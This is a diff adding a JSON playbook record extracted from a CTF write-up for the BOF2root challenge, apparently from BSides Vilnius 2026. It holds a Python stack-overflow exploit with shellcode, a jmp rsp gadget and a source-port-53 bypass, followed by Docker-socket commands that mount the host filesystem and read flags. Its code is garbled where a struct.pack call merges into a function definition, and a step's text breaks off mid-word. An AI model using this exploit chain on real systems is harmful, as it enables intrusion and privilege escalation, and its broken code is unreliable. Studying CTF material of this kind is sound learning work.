@@ -1,0 +1,205 @@
+{
+  "id": "zebalive-ctf-writeups-06cfef0436b4",
+  "technique_id": "TECH-B38F79172F173E6A",
+  "name": "BOF2root",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "dns",
+    "docker"
+  ],
+  "technologies": [
+    "Python",
+    "Docker"
+  ],
+  "description": "The gateway service was hidden behind a source-port ACL — it only answered connections originating from source port 53. Once I bound my client socket to port 53, the provided adminpanel binary fell to a textbook stack overflow into an executable stack (jmp rsp + shellcode). The shell landed inside a Docker container whose user was in the dockersock group, so the Docker socket became a read-only window onto the host filesystem — enough to collect all four flags.",
+  "concept": "Reproduce the documented solution for BOF2root and recover the flag.",
+  "objective": "Reproduce the documented solution for BOF2root and recover the flag.",
+  "prerequisites": [
+    "Python 3 (raw sockets with a pinned source port; no pwntools needed) A bit of shellcode and one jmp rsp gadget The Docker CLI, reachable from inside the container via the socket"
+  ],
+  "indicators": [
+    "Step 2: Overflow into an executable stack",
+    "Step 3: The Docker socket is the real root",
+    "Flags"
+  ],
+  "flag_method": {
+    "method": "← Back to BSides Vilnius 2026",
+    "location": "Flags",
+    "format": "BSIDES{...}"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "ZebaLive/ctf-writeups",
+    "url": "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/pwn/bof2root/writeup.md",
+    "author": "ZebaLive",
+    "license": "MIT",
+    "path": "docs/2026/bsides-vilnius/pwn/bof2root/writeup.md",
+    "commit": "dbf15d82f8ec91bab6a2e1198691d8cfe38a7516",
+    "retrieved_at": "2026-11-25T15:26:14.739330+00:00",
+    "content_sha256": "47c8f258a34274fd91b1308e2a1ab7edfcbbf39a4a606b4964b58773355400c4",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "3e15d8234c7757fbc1dbe2c4cc75c793fc1159eb1257cc80f2b977ad4897df09",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: unterminated string literal (detected at line 14) (<step-1>, line 14)"
+        }
+      ]
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/pwn/bof2root/writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2026/bsides-vilnius/pwn/bof2root/writeup.md"
+  ],
+  "source_repository": "ZebaLive/ctf-writeups",
+  "author": "ZebaLive",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T15:26:14.739510+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "BOF2root",
+      "buffer_overflow",
+      "Unknown"
+    ],
+    "services": [
+      "dns",
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "step-2-overflow-into-an-executable-stack",
+      "phase": "analysis",
+      "title": "Step 2: Overflow into an executable stack",
+      "action": "The adminpanel ELF was the easy part once I could reach it: non-PIE, executable stack, and a function that reads 0x100 bytes into a 0x40 buffer. With a jmp rsp gadget sitting at 0x401210, the recipe is the most classic one there is — 72 bytes of padding, the gadget address, then /bin/sh shellcode placed right where rsp points after the return.",
+      "purpose": "",
+      "precondition": "Python 3 (raw sockets with a pinned source port; no pwntools needed) A bit of shellcode and one jmp rsp gadget The Docker CLI, reachable from inside the container via the socket",
+      "command": "",
+      "code": "import select\nimport socket\nimport struct\nimport time\n\nHOST = \"{target_ip}\"\nPORT = 8443\nSOURCE_PORT = 53\nJMP_RSP = 0x401210\n\nSHELLCODE = bytes.fromhex(\n    \"4831f65648bf2f62696e2f2f736857545f6a3b58990f05\"\n)\nPAYLOAD = b\"A\" * 72 + struct.pack(\" str:\n    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\n    if hasattr(socket, \"SO_REUSEPORT\"):\n        sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1)\n    sock.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack(\"ii\", 1, 0))\n    sock.settimeout(8)\n    sock.bind((\"\", SOURCE_PORT))\n    sock.connect((HOST, PORT))\n\n    sock.recv(4096)\n    sock.sendall(PAYLOAD)\n    time.sleep(0.3)\n    sock.recv(4096)\n    sock.sendall((command + \"\\n\").encode())\n\n    output = b\"\"\n    sock.setblocking(False)\n    deadline = time.time() + timeout\n    while time.time() < deadline:\n        readable, _, _ = select.select([sock], [], [], 0.5)\n        if readable:\n            chunk = sock.recv(32768)\n            if not chunk:\n                break\n            output += chunk\n    sock.close()\n    return output.decode(\"latin1\", errors=\"replace\")",
+      "language": "python",
+      "tool": "",
+      "expected": "return.",
+      "next_step": "Step 3: The Docker socket is the real root",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-the-docker-socket-is-the-real-root",
+      "phase": "analysis",
+      "title": "Step 3: The Docker socket is the real root",
+      "action": "The shell landed as user ctf *inside a container*, not on the host. But id showed membership in the dockersock group — and access to the Docker socket is effectively root on the host. From there I could launch throwaway containers that mount the host filesystem read-only (-v /:/host:ro) and read whatever I wanted. The only wrinkle: the root flag was an *executable* at /host/root/root_flag, and running it directly failed on a GLIBC mismatch (container runtime vs host binary). The fix was to chroo",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "command = r'''\necho __BOF__\ncat /home/ctf/bof.txt\n\necho __USER__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  grep -aoh \"BSIDES{[^}]*}\" /host/home/ubuntu/user.txt\n'\n\necho __DOCKER__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  find /host -path /host/proc -prune -o -path /host/sys -prune -o -path /host/dev -prune -o -name docker.txt -print 2>/dev/null |\n  head -1 |\n  while read f; do grep -aoh \"BSIDES{[^}]*}\" \"$f\"; done\n'\n\necho __ROOT__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  chroot /host /root/root_flag 2>/dev/null | grep -aoh \"BSIDES{[^}]*}\"\n'\n'''\n\nprint(run_remote(command))",
+      "language": "python",
+      "tool": "",
+      "expected": "showed membership in the dockersock group — and access to the Docker socket is effectively root on the host.",
+      "next_step": "Flags",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flags",
+      "phase": "flag_recovery",
+      "title": "Flags",
+      "action": "← Back to BSides Vilnius 2026",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "bof.txt:    <REDACTED_FLAG>\ndocker.txt: <REDACTED_FLAG>\nuser.txt:   <REDACTED_FLAG>\nroot.txt:   <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-2-overflow-into-an-executable-stack",
+      "phase": "analysis",
+      "title": "Step 2: Overflow into an executable stack",
+      "action": "The adminpanel ELF was the easy part once I could reach it: non-PIE, executable stack, and a function that reads 0x100 bytes into a 0x40 buffer. With a jmp rsp gadget sitting at 0x401210, the recipe is the most classic one there is — 72 bytes of padding, the gadget address, then /bin/sh shellcode placed right where rsp points after the return.",
+      "purpose": "",
+      "precondition": "Python 3 (raw sockets with a pinned source port; no pwntools needed) A bit of shellcode and one jmp rsp gadget The Docker CLI, reachable from inside the container via the socket",
+      "command": "",
+      "code": "import select\nimport socket\nimport struct\nimport time\n\nHOST = \"{target_ip}\"\nPORT = 8443\nSOURCE_PORT = 53\nJMP_RSP = 0x401210\n\nSHELLCODE = bytes.fromhex(\n    \"4831f65648bf2f62696e2f2f736857545f6a3b58990f05\"\n)\nPAYLOAD = b\"A\" * 72 + struct.pack(\" str:\n    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\n    if hasattr(socket, \"SO_REUSEPORT\"):\n        sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1)\n    sock.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack(\"ii\", 1, 0))\n    sock.settimeout(8)\n    sock.bind((\"\", SOURCE_PORT))\n    sock.connect((HOST, PORT))\n\n    sock.recv(4096)\n    sock.sendall(PAYLOAD)\n    time.sleep(0.3)\n    sock.recv(4096)\n    sock.sendall((command + \"\\n\").encode())\n\n    output = b\"\"\n    sock.setblocking(False)\n    deadline = time.time() + timeout\n    while time.time() < deadline:\n        readable, _, _ = select.select([sock], [], [], 0.5)\n        if readable:\n            chunk = sock.recv(32768)\n            if not chunk:\n                break\n            output += chunk\n    sock.close()\n    return output.decode(\"latin1\", errors=\"replace\")",
+      "language": "python",
+      "tool": "",
+      "expected": "return.",
+      "next_step": "Step 3: The Docker socket is the real root",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-the-docker-socket-is-the-real-root",
+      "phase": "analysis",
+      "title": "Step 3: The Docker socket is the real root",
+      "action": "The shell landed as user ctf *inside a container*, not on the host. But id showed membership in the dockersock group — and access to the Docker socket is effectively root on the host. From there I could launch throwaway containers that mount the host filesystem read-only (-v /:/host:ro) and read whatever I wanted. The only wrinkle: the root flag was an *executable* at /host/root/root_flag, and running it directly failed on a GLIBC mismatch (container runtime vs host binary). The fix was to chroo",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "command = r'''\necho __BOF__\ncat /home/ctf/bof.txt\n\necho __USER__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  grep -aoh \"BSIDES{[^}]*}\" /host/home/ubuntu/user.txt\n'\n\necho __DOCKER__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  find /host -path /host/proc -prune -o -path /host/sys -prune -o -path /host/dev -prune -o -name docker.txt -print 2>/dev/null |\n  head -1 |\n  while read f; do grep -aoh \"BSIDES{[^}]*}\" \"$f\"; done\n'\n\necho __ROOT__\ndocker run --rm --network none -v /:/host:ro --entrypoint /bin/sh a90625cff106 -c '\n  chroot /host /root/root_flag 2>/dev/null | grep -aoh \"BSIDES{[^}]*}\"\n'\n'''\n\nprint(run_remote(command))",
+      "language": "python",
+      "tool": "",
+      "expected": "showed membership in the dockersock group — and access to the Docker socket is effectively root on the host.",
+      "next_step": "Flags",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flags",
+      "phase": "flag_recovery",
+      "title": "Flags",
+      "action": "← Back to BSides Vilnius 2026",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "bof.txt:    <REDACTED_FLAG>\ndocker.txt: <REDACTED_FLAG>\nuser.txt:   <REDACTED_FLAG>\nroot.txt:   <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T15:26:14.805769+00:00",
+  "updated_at": "2026-11-25T16:19:47.578927+00:00"
+}
